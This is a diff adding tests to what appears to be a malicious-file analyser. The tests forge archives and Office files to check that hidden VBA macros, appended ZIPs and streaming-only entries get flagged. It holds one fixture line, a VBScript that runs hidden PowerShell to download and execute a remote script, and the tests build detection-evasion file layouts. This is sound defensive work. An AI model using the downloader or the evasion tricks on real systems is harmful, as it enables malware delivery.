@@ -191,3 +191,107 @@ for (const rel of STRUCTURED) {
     }
   });
 }
+
+// ── What another reader shows ───────────────────────────────────────────────
+
+const VBS = 'Set s = CreateObject("WScript.Shell")\r\ns.Run "powershell -nop -w hidden -c iex (iwr http://203.0.113.7/a.ps1)"\r\n';
+
+test('an entry only a streaming reader reaches (a deflate stream that ends inside the central size) is analysed', async () => {
+  const hidden = Z.forgeLocal({ name: 'evil.vbs', data: read('windows-scripts/example.vbs') }).bytes;
+  const front = Z.forgeLocal({ name: 'readme.txt', data: 'Release notes.\n', flags: 8 });
+  const b = Z.forge([{ name: 'readme.txt', data: 'Release notes.\n', flags: 8, after: hidden, ccsize: front.body.length + 16 + hidden.length }]);
+  const r = await analyse(b, 'notes.zip');
+  assert.equal(r.tier, 'critical', r.drivers.join(' | '));
+});
+
+test('a ZIP appended to a RAR, a 7-Zip archive, a cabinet, a disk image, a shortcut: readers from the end open it, Loupe analyses it', async () => {
+  const z = Z.zip([['invoice.vbs', read('windows-scripts/example.vbs')]]);
+  for (const rel of ['archives/example.rar', 'archives/example.7z', 'archives/example.cab', 'archives/example.iso', 'windows-scripts/example.lnk']) {
+    const r = await analyse(Buffer.concat([read(rel), z]), 'invoice.zip');
+    assert.equal(r.tier, 'critical', `${rel}: ${r.drivers.join(' | ')}`);
+    assert.ok(r.drivers.some(d => /ZIP archive at byte/.test(d)), `${rel}: ${r.drivers.join(' | ')}`);
+  }
+});
+
+test('a binary workbook (.xlsb) is a workbook: detected by its parts, its VBA project read as one, whatever its name', async () => {
+  const XLSX = require(path.join(REPO, 'vendor', 'xlsx.full.min.js'));
+  const wb = XLSX.utils.book_new();
+  XLSX.utils.book_append_sheet(wb, XLSX.utils.aoa_to_sheet([['Invoice', 42]]), 'Sheet1');
+  const parts = Z.entries(XLSX.write(wb, { bookType: 'xlsb', type: 'buffer' }))
+    .concat([['xl/vbaProject.bin', Z.entries(read('office/example.docm')).find(e => e[0] === 'word/vbaProject.bin')[1]]]);
+  for (const name of ['book.xlsb', '5d41402abc4b2a76b9719d911017c592']) {
+    const r = await analyse(Z.zip(parts), name);
+    assert.equal(r.format, 'xlsx', name);
+    assert.equal(r.tier, 'critical', `${name}: ${r.drivers.join(' | ')}`);
+    assert.ok(r.rows.some(x => /Contains macros|AutoOpen|auto-exec/i.test(x)), `${name}: ${r.rows.join(' | ')}`);
+  }
+});
+
+// ── Office documents saved as text ──────────────────────────────────────────
+// Word opens each of these and runs the macros it carries.
+
+const VBA = () => Z.entries(read('office/example.docm')).find(e => e[0] === 'word/vbaProject.bin')[1];
+function activeMime(ole) {
+  const zl = require('node:zlib');
+  const size = Buffer.alloc(4); size.writeUInt32LE(ole.length);
+  const head = Buffer.concat([Buffer.from('ActiveMime\0\0\x01\0\0\0', 'latin1'), Buffer.from([0xf0, 0xff, 0xff, 0xff]), Buffer.alloc(30)]);
+  head.writeUInt16LE(0x32 - 46 + 2, 0x1E);
+  return Buffer.concat([head.subarray(0, 0x32 - 4), size, zl.deflateSync(ole)]);
+}
+
+test('a flat OPC package, Word 2003 XML and an MHT web page with a VBA project: the project is analysed, under any name', async () => {
+  const b64 = (b) => b.toString('base64').replace(/.{76}/g, '$&\n');
+  const opc = '<?xml version="1.0" standalone="yes"?>\n<?mso-application progid="Word.Document"?>\n'
+    + '<pkg:package xmlns:pkg="http://schemas.microsoft.com/office/2006/xmlPackage">'
+    + '<pkg:part pkg:name="/word/document.xml" pkg:contentType="application/vnd.ms-word.document.macroEnabled.main+xml"><pkg:xmlData><w:document xmlns:w="x"/></pkg:xmlData></pkg:part>'
+    + `<pkg:part pkg:name="/word/vbaProject.bin" pkg:contentType="application/vnd.ms-office.vbaProject"><pkg:binaryData>${b64(VBA())}</pkg:binaryData></pkg:part></pkg:package>\n`;
+  const w03 = '<?xml version="1.0" encoding="UTF-8" standalone="yes"?>\n<?mso-application progid="Word.Document"?>\n'
+    + '<w:wordDocument xmlns:w="http://schemas.microsoft.com/office/word/2003/wordml" w:macrosPresent="yes"><w:docSuppData>'
+    + `<w:binData w:name="editdata.mso">${b64(activeMime(VBA()))}</w:binData></w:docSuppData><w:body/></w:wordDocument>\n`;
+  const mht = ['MIME-Version: 1.0', 'Content-Type: multipart/related; boundary="----=_NextPart_01"', '', '------=_NextPart_01',
+    'Content-Location: file:///C:/doc.htm', 'Content-Type: text/html; charset="utf-8"', '', '<html><body>Invoice</body></html>', '',
+    '------=_NextPart_01', 'Content-Location: file:///C:/doc_files/editdata.mso', 'Content-Transfer-Encoding: base64', 'Content-Type: application/x-mso', '',
+    activeMime(VBA()).toString('base64').replace(/.{76}/g, '$&\r\n'), '', '------=_NextPart_01--', ''].join('\r\n');
+  for (const [text, names] of [[opc, ['invoice.xml', 'invoice.doc']], [w03, ['invoice.xml', 'invoice.doc']], [mht, ['invoice.mht', 'invoice.doc']]]) {
+    for (const name of names) {
+      const r = await analyse(Buffer.from(text), name);
+      assert.ok(RANK[r.tier] >= RANK.high, `${name}: ${r.tier} ${r.drivers.join(' | ')}`);
+      assert.ok(r.all.some(x => /Office document saved as one XML file|Word 2003 XML document|single-file web page/.test(x)), `${name}: ${r.rows.join(' | ')}`);
+    }
+  }
+});
+
+test('text under a .doc / .xls name is read for what it is, not as a broken compound file; a pre-97 Word file is a note', async () => {
+  const html = await analyse(Buffer.from('<html><body><p>Quarterly figures</p></body></html>\n'), 'report.doc');
+  assert.equal(html.format, 'html');
+  assert.ok(!html.rows.some(x => /compound-file/.test(x)), html.rows.join(' | '));
+  const tsv = await analyse(Buffer.from('name\tamount\nalpha\t1\nbeta\t2\n'), 'export.xls');
+  assert.notEqual(tsv.format, 'xls');
+  // Word for Windows 2.0: its own header (0xA5DB), not a compound file.
+  const w2 = Buffer.concat([Buffer.from([0xDB, 0xA5, 0x2D, 0x00]), Buffer.alloc(1020, 0x20)]);
+  const r = await analyse(w2, 'letter.doc');
+  assert.equal(r.tier, 'low', r.drivers.join(' | '));
+  assert.ok(r.rows.some(x => /before Word 97/.test(x)), r.rows.join(' | '));
+});
+
+test('compound-file headers Office reads past (a wrong FAT count, a mini-stream cutoff that is not 4,096) keep the verdict', async () => {
+  const src = read('office/ole-objects.ppt');
+  for (const [at, value] of [[0x2C, 0], [0x38, 0xFFFFFFFF]]) {
+    const b = Buffer.from(src);
+    b.writeUInt32LE(value, at);
+    const r = await analyse(b, 'deck.ppt');
+    assert.equal(r.tier, 'critical', `header 0x${at.toString(16)} = ${value}: ${r.drivers.join(' | ')}`);
+  }
+  // The root entry gone: the tree of streams cannot be found, and it says so.
+  const b = Buffer.from(src);
+  const dirAt = 512 + b.readUInt32LE(0x30) * 512;
+  b.fill(0, dirAt, dirAt + 128);
+  const r = await analyse(b, 'deck.ppt');
+  assert.ok(RANK[r.tier] >= RANK.medium && said(r, /root entry is damaged/), `${r.tier}: ${r.drivers.join(' | ')}`);
+});
+
+test('a macro part whose local header gives another name: read under the central name Word uses, and the local one', async () => {
+  const r = await analyse(Z.renameLocal(docm(), 'word/vbaProject.bin', 'word/vbaProjecx.bin'), 'invoice.docm');
+  assert.equal(r.tier, 'critical', r.drivers.join(' | '));
+  assert.ok(said(r, /disagree on 1 file name/), r.rows.join(' | '));
+});
